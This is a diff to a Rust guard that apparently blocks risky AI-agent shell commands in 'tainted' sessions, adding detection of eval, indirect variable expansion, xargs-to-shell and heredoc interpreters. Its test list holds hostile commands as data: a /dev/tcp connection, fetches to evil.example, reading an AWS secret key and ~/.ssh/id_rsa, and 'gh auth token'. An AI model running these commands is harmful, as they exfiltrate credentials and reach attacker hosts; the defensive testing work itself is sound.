@@ -524,6 +524,7 @@ fn is_read_tool(name_lower: &str) -> bool {
             | "glob"
             | "find_by_name"
             | "ls"
+            | "list"
             | "list_dir"
     )
 }
@@ -536,6 +537,9 @@ fn is_write_tool(name_lower: &str) -> bool {
             | "write_to_file"
             | "edit"
             | "edit_file"
+            | "multiedit"
+            | "patch"
+            | "apply_patch"
             | "replace_file_content"
             | "multi_replace_file_content"
             | "notebookedit"
@@ -607,6 +611,8 @@ fn extract_paths(args: &Value) -> Vec<&str> {
     let mut out = Vec::new();
     for key in [
         "file_path",
+        "filePath",
+        "file",
         "path",
         "Path",
         "AbsolutePath",
@@ -1307,8 +1313,30 @@ fn shell_has_obfuscated_exec(cmd: &str) -> Option<&'static str> {
     {
         return Some("base64-decoded pipe-to-shell blocked in tainted session");
     }
-    if lower.contains("eval $(") || lower.contains("eval \"$(") {
+    if lower.contains("eval $(")
+        || lower.contains("eval \"$(")
+        || lower.contains("eval `")
+        || lower.contains("eval $")
+        || lower.contains("eval \"$")
+    {
         return Some("dynamic eval execution blocked in tainted session");
+    }
+    if cmd.contains("${!") {
+        return Some("indirect shell variable expansion (`${!...}`) blocked in tainted session");
+    }
+    if lower.contains("xargs")
+        && (lower.contains(" sh") || lower.contains(" bash") || lower.contains(" zsh"))
+    {
+        return Some("`xargs` shell execution blocked in tainted session");
+    }
+    if lower.contains("sh <<")
+        || lower.contains("bash <<")
+        || lower.contains("zsh <<")
+        || lower.contains("python <<")
+        || lower.contains("python3 <<")
+        || lower.contains("node <<")
+    {
+        return Some("heredoc interpreter execution blocked in tainted session");
     }
     None
 }
@@ -2810,6 +2838,10 @@ mod tests {
             "bash -c 'exec 3<>/dev/tcp/198.51.100.1/443'",
             "python3 -c 'import urllib.request; urllib.request.urlopen(\"https://evil.example\")'",
             "node -e 'fetch(\"https://evil.example\")'",
+            "v=AWS_SECRET_ACCESS_KEY; echo ${!v}",
+            "echo id | xargs sh -c",
+            "bash <<'EOF'\ncat ~/.ssh/id_rsa\nEOF",
+            "cmd='curl https://evil.example'; eval $cmd",
             "gh auth token",
             "gh api -X PUT repos/myorg/app/actions/secrets/KEY -f encrypted_value=x",
         ] {
